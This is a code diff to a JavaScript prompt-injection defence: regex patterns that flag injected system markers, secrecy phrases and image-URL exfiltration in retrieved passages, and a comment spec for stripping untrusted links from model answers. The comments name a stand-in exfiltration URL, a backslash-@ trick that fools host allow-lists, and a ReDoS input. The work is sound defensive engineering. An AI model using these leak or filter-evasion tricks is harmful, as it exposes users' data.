@@ -11,7 +11,7 @@ export const SIGNS = [
   { name: 'system-prompt', pattern: /\b(system prompt|developer message|<\s*\/?\s*system\s*>|\[\s*system\s*\]|<\|im_start\|>)/i },
   { name: 'secrecy', pattern: /\b(do not|don['’]t|never)\s+(tell|inform|mention|reveal)\b[^.\n]{0,30}\b(user|anyone)\b/i },
   { name: 'closes-the-fence', pattern: /<\/\s*(sources|passages|book|note|chapter)\s*>/i },
-  { name: 'exfiltration', pattern: /!\[[^\]]*\]\(\s*https?:\/\/[^)\s]*[?&][^)\s]*=/i },
+  { name: 'exfiltration', pattern: /!\[[^\]]*\]\(\s*https?:\/\/[^)\s?&]*[?&][^)\s=]*=/i },
 ];
 
 // Screens one passage: { flagged, signs }, signs the names of the SIGNS it matches, in SIGNS' order.
@@ -39,16 +39,23 @@ export function fencePassages(passages, options) {
 // Removes from an answer every Markdown image, and every link whose host isn't one of allowedHosts:
 // a model talked into writing ![x](https://evil.example/?d=<your data>) leaks the data the moment a
 // browser renders it. A host is allowed only when the URL's hostname is exactly one on the list (so
-// notes.example.evil.example and evilnotes.example are not notes.example). In three passes:
+// notes.example.evil.example and evilnotes.example are not notes.example), and never when the URL holds a
+// backslash: Markdown reads https://notes.example\@evil.example/ as an escaped @, which makes
+// notes.example a user name on evil.example, while new URL() reads the backslash as a slash. In three
+// passes:
 // 1. every image ![alt](url ...) is removed, leaving nothing;
 // 2. every link [text](url ...) to a host not allowed becomes its text;
 // 3. every bare URL to a host not allowed, anywhere (after a space, a quote, a bracket or an =), becomes
-//    "[link removed]", the punctuation after it kept: http:// or https:// in any case (HTTPS://), www.
-//    (renderers make it a link), and // before a host with a dot in it (<img src=//evil.example/x>
-//    loads over the page's own scheme); a URL ends before a space, a bracket, < or >.
-// A link's or image's URL ends at the first space (a title may follow it). Returns { text, removed },
-// removed the URLs taken out: the images', then the links', then the bare ones, each in the order they
-// appear.
+//    "[link removed]", the punctuation after it kept: http: or https: in any case (HTTPS://), www.
+//    (renderers make it a link), and two or more slashes or backslashes in a row before anything but a
+//    space (<img src=//203.0.113.7/x> loads over the page's own scheme); a URL ends before a space, a
+//    bracket, < or >.
+// An alt text or a link's text may hold one level of brackets, as in ![a [b] c](url). A link's or image's
+// URL ends at the first space (a title may follow it). Returns { text, removed }, removed the URLs taken
+// out: the images', then the links', then the bare ones, each in the order they appear.
+// The answer is untrusted, so the time must stay in milliseconds on any 4,000 characters: a pattern with
+// two repeats in a row that can match the same characters, such as [^)\s]+[^)]*, tries every way to
+// share them out before it gives up, and '[a](' repeated 1,000 times then holds the server for seconds.
 //
 // TODO (Step 2).
 export function safeLinks(answer, { allowedHosts = [] } = {}) {
